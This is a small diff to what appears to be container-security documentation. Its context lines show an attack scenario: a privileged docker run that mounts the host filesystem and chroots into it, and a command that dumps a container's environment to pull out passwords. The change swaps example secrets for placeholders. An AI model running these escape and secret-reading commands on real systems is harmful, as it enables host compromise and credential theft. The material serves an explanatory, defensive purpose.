@@ -206,8 +206,8 @@ docker run --privileged -v /:/host alpine chroot /host bash
 ----
 # Attacker compromises container
 docker exec nginx-1 env | grep PASSWORD
-# DATABASE_PASSWORD=supersecret123
-# API_KEY=sk-1234567890
+# DATABASE_PASSWORD=YOUR_PASSWORD_HERE
+# API_KEY=YOUR_PASSWORD_HERE
 ----
 
 *Result*: 🔴 SECRETS STOLEN
